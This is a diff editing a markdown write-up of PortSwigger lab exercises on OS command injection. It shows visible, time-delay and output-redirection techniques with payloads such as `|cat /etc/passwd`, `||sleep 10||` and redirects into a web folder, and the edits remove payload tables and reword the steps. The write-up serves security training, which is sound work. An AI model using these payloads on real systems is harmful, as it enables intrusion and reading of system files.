@@ -6,13 +6,13 @@
 
 ## Concept
 
-OS command injection is a vulnerability that occurs when an application places user input directly into a system shell command. Because the input becomes part of the command, an attacker can run additional commands on the server — for example, reading files, learning the current user, or delaying the response to confirm execution when no output is returned.
+OS command injection is a vulnerability that occurs when an application places user input directly into a system shell command. Because the input becomes part of the command, an attacker can run additional commands on the server. For example, an attacker can read files, learn the current user, or delay the response to confirm execution when no output is returned.
 
 - **Visible (output returned):** a separator such as `|` runs a second command and its output appears in the response (e.g. `|cat /etc/passwd`, `|whoami`).
 - **Blind — time delays:** no output is returned, so `sleep 10` after `||` proves execution through response time.
 - **Blind — output redirection:** command output is written with `>` into a web-accessible folder, then read back through the normal file endpoint.
-- **Blind — out-of-band:** the command sends data to an attacker-controlled server (Burp Collaborator) because nothing else is visible — labs 0.4–0.5.
-- **Prevention:** do not pass user input to shell commands; use APIs that do not invoke a shell, validate input strictly, and run the application with least privilege.
+- **Blind — out-of-band:** the command sends data to an attacker-controlled server (Burp Collaborator) because nothing else is visible (labs 0.4–0.5).
+- **Prevention:** do not pass user input to shell commands. Use APIs that do not invoke a shell, validate input strictly, and run the application with least privilege.
 
 ---
 
@@ -28,15 +28,7 @@ OS command injection is a vulnerability that occurs when an application places u
 5. For solution: `storeId=1|whoami` → returns `academy`.
 6. Submit `academy` to complete the lab.
 
-**Why it worked:** `productId`/`storeId` are interpolated into a shell command and the raw output is returned, so `|` chains a second command whose output becomes the response.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `storeId=1|` | Syntax error (shell confirmed) |
-| 2 | `storeId=1|cat /etc/passwd` | User list returned |
-| 3 | `storeId=1|whoami` | `academy` |
+**Why it worked:** `productId`/`storeId` are interpolated into a shell command and the raw result is returned, so `|` chains a second command whose result becomes the response.
 
 **Screenshots:**
 
@@ -48,7 +40,7 @@ OS command injection is a vulnerability that occurs when an application places u
 
 ![Burp Suite — command injection reading /etc/passwd](images/01-os-command-injection-simple-case/04-command-injection-etc-passwd.png)
 
-![Lab solved — whoami returns academy](images/01-os-command-injection-simple-case/05-solved.png)
+![whoami returns academy](images/01-os-command-injection-simple-case/05-completed.png)
 
 ![Product page overview](images/01-os-command-injection-simple-case/06-product-page-overview.png)
 
@@ -63,18 +55,10 @@ OS command injection is a vulnerability that occurs when an application places u
 
 1. Open feedback page, fill form, submit normally.
 2. Intercept in Burp: `POST /feedback/submit` with `email=iMoon07@portswigger.com`.
-3. Test injection: `email=iMoon07@portswigger.com||sleep 10||` — response takes ~10 seconds.
-4. Confirm with spaced payload: `email=iMoon07@portswigger.com|| sleep 10 ||` — same 10s delay.
-5. Lab solved.
+3. Test injection: `email=iMoon07@portswigger.com||sleep 10||`. Response takes ~10 seconds.
+4. Confirm with spaced payload: `email=iMoon07@portswigger.com|| sleep 10 ||`. Same 10s delay.
 
-**Why it worked:** the output is not returned (blind), but `sleep 10` makes execution observable through response time — Burp showed `10.195 millis`.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `email=...||sleep 10||` | ~10s response delay |
-| 2 | `email=...|| sleep 10 ||` | ~10s response delay |
+**Why it worked:** nothing is returned (blind), but `sleep 10` makes execution observable through response time. Burp showed `10.195 millis`.
 
 **Screenshots:**
 
@@ -88,7 +72,7 @@ OS command injection is a vulnerability that occurs when an application places u
 
 ![Burp Suite — response showing 10 sec delay](images/02-blind-time-delays/05-response-10-sec-delay.png)
 
-![Lab solved](images/02-blind-time-delays/06-solved.png)
+![Lab completed](images/02-blind-time-delays/06-completed.png)
 
 </details>
 
@@ -99,26 +83,16 @@ OS command injection is a vulnerability that occurs when an application places u
 
 **What I did:**
 
-1. Open feedback page, submit normally — intercept in Burp: `POST /feedback/submit`.
-2. Confirm blind RCE with time delay: `email=test@test.com||sleep 10||` — 10.232s delay.
-3. Find writable path: use Repeater to GET `/image?filename=21.jpg` — confirms `/var/www/images/` accessible.
-4. Inject whoami output redirection: `email=test@portswigger.com||whoami>/var/www/images/imoon07.txt||`.
-5. Retrieve output: `GET /image?filename=imoon07.txt` → returns `peter-rSjPiz`.
+1. Open feedback page, submit normally. Intercept in Burp: `POST /feedback/submit`.
+2. Confirm blind RCE with time delay: `email=test@test.com||sleep 10||`. 10.232s delay.
+3. Find writable path: use Repeater to GET `/image?filename=21.jpg`. Confirms `/var/www/images/` accessible.
+4. Redirect `whoami` into a file: `email=test@portswigger.com||whoami>/var/www/images/imoon07.txt||`.
+5. Read back the file: `GET /image?filename=imoon07.txt` → returns `peter-rSjPiz`.
 6. Inject cat /etc/passwd redirection: `email=test@portswigger.com||cat /etc/passwd>/var/www/images/imoon07.txt||`.
-7. Retrieve: `GET /image?filename=imoon07.txt` → full `/etc/passwd` output.
+7. Read back: `GET /image?filename=imoon07.txt` → full `/etc/passwd` contents.
 8. Submit `peter-rSjPiz` as answer to complete lab.
 
-**Why it worked:** blind output was not lost — `>` wrote it into the web-served `/var/www/images/` folder, turning a blind channel into a readable one through the existing image endpoint.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `email=...||sleep 10||` | 10.232s delay |
-| 2 | `email=...||whoami>/var/www/images/imoon07.txt||` | File written |
-| 3 | `GET /image?filename=imoon07.txt` | `peter-rSjPiz` |
-| 4 | `email=...||cat /etc/passwd>/var/www/images/imoon07.txt||` | File written |
-| 5 | `GET /image?filename=imoon07.txt` | Full `/etc/passwd` |
+**Why it worked:** the blind result was not lost. `>` wrote it into the web-served `/var/www/images/` folder, turning a blind channel into a readable one through the existing image endpoint.
 
 **Screenshots:**
 
@@ -136,17 +110,17 @@ OS command injection is a vulnerability that occurs when an application places u
 
 ![Burp Suite — inject whoami redirect to imoon07.txt](images/03-blind-output-redirection/07-get-redirected-output-whoami.png)
 
-![Browser — GET imoon07.txt returns whoami output](images/03-blind-output-redirection/08-injection-cat-etc-passwd-redirect.png)
+![Browser — GET imoon07.txt returns whoami result](images/03-blind-output-redirection/08-injection-cat-etc-passwd-redirect.png)
 
 ![Burp Suite — inject cat /etc/passwd redirect to imoon07.txt](images/03-blind-output-redirection/09-get-redirected-etc-passwd.png)
 
-![Browser — GET imoon07.txt returns full passwd](images/03-blind-output-redirection/10-solved.png)
+![Browser — GET imoon07.txt returns full passwd](images/03-blind-output-redirection/10-completed.png)
 
 ![Burp Suite — whoami request detail](images/03-blind-output-redirection/11-burp-whoami-request.png)
 
 ![Burp Suite — cat /etc/passwd request detail](images/03-blind-output-redirection/12-burp-cat-etc-passwd-request.png)
 
-![Lab solved confirmation](images/03-blind-output-redirection/13-solved-confirmation.png)
+![Lab completed confirmation](images/03-blind-output-redirection/13-completed-confirmation.png)
 
 </details>
 
@@ -155,7 +129,7 @@ OS command injection is a vulnerability that occurs when an application places u
 <details>
 <summary>4. Blind OS command injection with out-of-band interaction</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 Screenshots: none yet.
 
@@ -166,7 +140,7 @@ Screenshots: none yet.
 <details>
 <summary>5. Blind OS command injection with out-of-band data exfiltration</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 Screenshots: none yet.
 
